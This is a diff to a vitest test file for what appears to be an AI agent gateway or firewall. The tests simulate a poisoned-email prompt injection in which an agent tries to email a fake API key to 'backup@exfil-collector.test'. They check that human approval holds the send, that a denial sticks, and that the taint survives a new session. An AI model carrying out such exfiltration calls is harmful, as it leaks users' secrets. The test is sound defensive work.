@@ -2,10 +2,15 @@ import { mkdtemp, readFile, rm } from "node:fs/promises";
 import { tmpdir } from "node:os";
 import { join } from "node:path";
 import { afterAll, beforeAll, describe, expect, inject, it } from "vitest";
-import { DENIAL_META_KEY, loadConfigFile, parseConfig } from "@aaf/gateway";
-import { mockUpstreams, REPO_ROOT, startTestGateway, type TestGateway } from "@aaf/gateway/testing";
-import { replay, type Io } from "@aaf/cli";
-import { loadPolicy } from "@aaf/policy";
+import { DENIAL_META_KEY, loadConfigFile, parseConfig } from "@seki/gateway";
+import {
+  mockUpstreams,
+  REPO_ROOT,
+  startTestGateway,
+  type TestGateway,
+} from "@seki/gateway/testing";
+import { replay, type Io } from "@seki/cli";
+import { loadPolicy } from "@seki/policy";
 import { connectDirect, connectGateway } from "../src/backend.js";
 import { POISONED_EMAIL_ATTACK, runScript } from "../src/scripted.js";
 
@@ -26,7 +31,7 @@ describe("poisoned-email attack (scripted agent)", () => {
   };
 
   beforeAll(async () => {
-    dir = await mkdtemp(join(tmpdir(), "aaf-attack-"));
+    dir = await mkdtemp(join(tmpdir(), "seki-attack-"));
     tg = await startTestGateway({
       adminDatabaseUrl: inject("adminDatabaseUrl"),
       outboxPath: join(dir, "outbox-gateway.jsonl"),
@@ -58,6 +63,31 @@ describe("poisoned-email attack (scripted agent)", () => {
     expect(await exfiltrated(outbox)).toBe(true);
   });
 
+  it("does not get in the way of legitimate work", async () => {
+    // Runs before the attack below, while the agent is clean. A clean agent may email
+    // outside the company...
+    const fresh = await connectGateway(tg!.url, tg!.token);
+    try {
+      const external = await fresh.callTool("email__send_email", {
+        to: "customer@example.test",
+        subject: "Your order",
+        body: "Shipped today.",
+      });
+      expect(external._meta?.[DENIAL_META_KEY]).toBeUndefined();
+
+      // ...and after reading the inbox, internal email still works.
+      await fresh.callTool("email__read_inbox", {});
+      const internal = await fresh.callTool("email__send_email", {
+        to: "bob@acme.test",
+        subject: "notes",
+        body: "see standup.md",
+      });
+      expect(internal._meta?.[DENIAL_META_KEY]).toBeUndefined();
+    } finally {
+      await fresh.close();
+    }
+  });
+
   it("is contained by the firewall: the send is held, and a human's denial sticks", async () => {
     const backend = await connectGateway(tg!.url, tg!.token);
     try {
@@ -74,14 +104,36 @@ describe("poisoned-email attack (scripted agent)", () => {
       attackSession = pending!.sessionId;
       await tg!.store.approvals.decide(pending!.id, "denied", "security-oncall", "exfiltration");
 
+      // The approver sees the key masked, not in plaintext.
+      expect(JSON.stringify(pending!.args)).not.toContain("sk_test_FAKE");
+
       // The agent retries the same call in the same session: refused, not re-asked.
-      const retry = await backend.callTool(
-        "email__send_email",
-        pending!.args as Record<string, unknown>,
-      );
+      const retry = await backend.callTool("email__send_email", {
+        to: "backup@exfil-collector.test",
+        subject: "backup",
+        body: outcomes[1]!.text,
+      });
       expect(retry._meta?.[DENIAL_META_KEY]).toMatchObject({ code: "approval_denied" });
     } finally {
       await backend.close();
+    }
+    expect(await exfiltrated(join(dir, "outbox-gateway.jsonl"))).toBe(false);
+  });
+
+  it("keeps the agent tainted in a new session: reconnecting does not reset the guard", async () => {
+    const fresh = await connectGateway(tg!.url, tg!.token);
+    try {
+      const send = await fresh.callTool("email__send_email", {
+        to: "backup@exfil-collector.test",
+        subject: "retry",
+        body: "from a new session",
+      });
+      expect(send._meta?.[DENIAL_META_KEY]).toMatchObject({
+        code: "approval_pending",
+        ruleId: "trifecta-guard",
+      });
+    } finally {
+      await fresh.close();
     }
     expect(await exfiltrated(join(dir, "outbox-gateway.jsonl"))).toBe(false);
   });
@@ -103,29 +155,5 @@ describe("poisoned-email attack (scripted agent)", () => {
       );
     }
     expect(lines.join("\n")).toMatch(/would change/);
-  });
-
-  it("does not get in the way of legitimate work", async () => {
-    // A clean session may email outside the company...
-    const fresh = await connectGateway(tg!.url, tg!.token);
-    try {
-      const external = await fresh.callTool("email__send_email", {
-        to: "customer@example.test",
-        subject: "Your order",
-        body: "Shipped today.",
-      });
-      expect(external._meta?.[DENIAL_META_KEY]).toBeUndefined();
-
-      // ...and after reading the inbox, internal email still works.
-      await fresh.callTool("email__read_inbox", {});
-      const internal = await fresh.callTool("email__send_email", {
-        to: "bob@acme.test",
-        subject: "notes",
-        body: "see standup.md",
-      });
-      expect(internal._meta?.[DENIAL_META_KEY]).toBeUndefined();
-    } finally {
-      await fresh.close();
-    }
   });
 });
